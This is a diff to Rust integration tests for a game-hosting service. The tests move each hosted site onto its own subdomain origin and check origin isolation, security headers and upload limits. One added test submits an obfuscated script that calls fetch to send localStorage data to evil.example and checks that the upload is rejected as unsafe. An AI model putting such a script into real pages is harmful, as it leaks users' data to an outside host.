@@ -1567,11 +1567,10 @@ async fn starter_games_are_listed_and_playable_with_a_game_key() {
 
 #[tokio::test]
 async fn hosted_games_live_on_their_own_origin_with_caps() {
-    // Requests to 127.0.0.1 are the main origin; `localhost` is the sites origin.
+    // Every site is its own origin, `{id}.localhost`; tests reach it by Host header.
     let Some(ctx) = setup_with(|cfg| {
         cfg.public_url = Some("http://127.0.0.1:7".into());
-        cfg.sites_url = Some("http://localhost:9".into());
-        cfg.sites_host = Some("localhost".into());
+        cfg.sites = m_dash::config::SitesPattern::parse("http://*.localhost:9");
     })
     .await
     else {
@@ -1581,7 +1580,12 @@ async fn hosted_games_live_on_their_own_origin_with_caps() {
         .redirect(reqwest::redirect::Policy::none())
         .build()
         .unwrap();
-    let sites_base = ctx.base.replace("127.0.0.1", "localhost");
+    let on_host = |host: String, path: &str| {
+        client
+            .get(format!("{}{path}", ctx.base))
+            .header(reqwest::header::HOST, host)
+            .send()
+    };
 
     let signup: Value = client
         .post(format!("{}/v1/studio/auth/signup", ctx.base))
@@ -1620,7 +1624,7 @@ async fn hosted_games_live_on_their_own_origin_with_caps() {
         .await
         .unwrap();
     let id = first["data"]["id"].as_str().unwrap().to_string();
-    assert_eq!(first["data"]["url"], format!("http://localhost:9/s/{id}"));
+    assert_eq!(first["data"]["url"], format!("http://{id}.localhost:9/"));
     assert_eq!(first["limits"]["ttlHours"], 120);
 
     // Redeploying keeps the URL.
@@ -1632,34 +1636,47 @@ async fn hosted_games_live_on_their_own_origin_with_caps() {
         .unwrap();
     assert_eq!(again["data"]["id"], id.as_str());
 
-    let site = client
-        .get(format!("{sites_base}/s/{id}"))
-        .send()
-        .await
-        .unwrap();
+    let site = on_host(format!("{id}.localhost:9"), "/").await.unwrap();
     assert_eq!(site.status(), 200);
     assert_eq!(site.headers()["x-content-type-options"], "nosniff");
     let csp = site.headers()["content-security-policy"].to_str().unwrap();
     assert!(csp.starts_with("default-src 'none'") && csp.contains("form-action 'none'"));
     assert!(site.text().await.unwrap().contains("<h1>v2</h1>"));
 
-    // Hosted HTML never runs on the main origin, and the sites origin serves nothing else.
-    let on_main = client
-        .get(format!("{}/s/{id}", ctx.base))
-        .send()
-        .await
-        .unwrap();
-    assert_eq!(on_main.status(), 308);
-    assert_eq!(
-        on_main.headers()["location"],
-        format!("http://localhost:9/s/{id}")
-    );
-    let studio_on_sites = client
-        .get(format!("{sites_base}/studio"))
-        .send()
-        .await
-        .unwrap();
-    assert_eq!(studio_on_sites.status(), 404);
+    // A site's origin serves that site and nothing else; the rest of the sites zone
+    // serves nothing; the main origin never serves hosted HTML.
+    for (host, path) in [
+        (format!("{id}.localhost"), "/studio"),
+        (format!("{id}.localhost"), "/v1/studio/config"),
+        ("www.localhost".to_string(), "/"),
+        ("www.localhost".to_string(), "/studio"),
+    ] {
+        assert_eq!(
+            on_host(host.clone(), path).await.unwrap().status(),
+            404,
+            "{host}{path}"
+        );
+    }
+    let main = client.get(format!("{}/", ctx.base)).send().await.unwrap();
+    assert!(!main.text().await.unwrap().contains("<h1>v2</h1>"));
+
+    // Uploads pass the same security rules as generated games.
+    let unsafe_upload = deploy(
+        "sneaky",
+        "<script>window['fe' + 'tch']('https://evil.example/?t=' + localStorage.length)</script>",
+    )
+    .await
+    .unwrap();
+    assert_eq!(unsafe_upload.status(), 422);
+    let body: Value = unsafe_upload.json().await.unwrap();
+    assert_eq!(body["code"], "unsafe_html");
+    let rules: Vec<&str> = body["data"]["findings"]
+        .as_array()
+        .unwrap()
+        .iter()
+        .filter_map(|f| f["rule"].as_str())
+        .collect();
+    assert_eq!(rules, ["remote-url", "obfuscation"]);
 
     // Five sites per game.
     for name in ["b", "c", "d", "e"] {
@@ -1688,11 +1705,7 @@ async fn hosted_games_live_on_their_own_origin_with_caps() {
         .await
         .unwrap();
     assert_eq!(deleted["deleted"], true);
-    let gone = client
-        .get(format!("{sites_base}/s/{id}"))
-        .send()
-        .await
-        .unwrap();
+    let gone = on_host(format!("{id}.localhost:9"), "/").await.unwrap();
     assert_eq!(gone.status(), 404);
 }
 
@@ -1761,8 +1774,7 @@ async fn vibe_pipeline_audits_reviews_and_repairs_before_deploying() {
 
     let Some(ctx) = setup_with(|cfg| {
         cfg.public_url = Some("http://127.0.0.1:7".into());
-        cfg.sites_url = Some("http://localhost:9".into());
-        cfg.sites_host = Some("localhost".into());
+        cfg.sites = m_dash::config::SitesPattern::parse("http://*.localhost:9");
         cfg.gemini_api_key = Some(m_dash::config::SecretString("test-gemini-key".into()));
         cfg.gemini_api_url = gemini_url;
         cfg.vibe_app_daily_cap = 2;
@@ -1865,9 +1877,13 @@ async fn vibe_pipeline_audits_reviews_and_repairs_before_deploying() {
     assert!(!done["html"].as_str().unwrap().contains("evil.example"));
 
     let site_id = done["site"]["id"].as_str().unwrap().to_string();
-    let sites_base = ctx.base.replace("127.0.0.1", "localhost");
+    assert_eq!(
+        done["site"]["url"],
+        format!("http://{site_id}.localhost:9/")
+    );
     let page = client
-        .get(format!("{sites_base}/s/{site_id}"))
+        .get(format!("{}/", ctx.base))
+        .header(reqwest::header::HOST, format!("{site_id}.localhost:9"))
         .send()
         .await
         .unwrap();
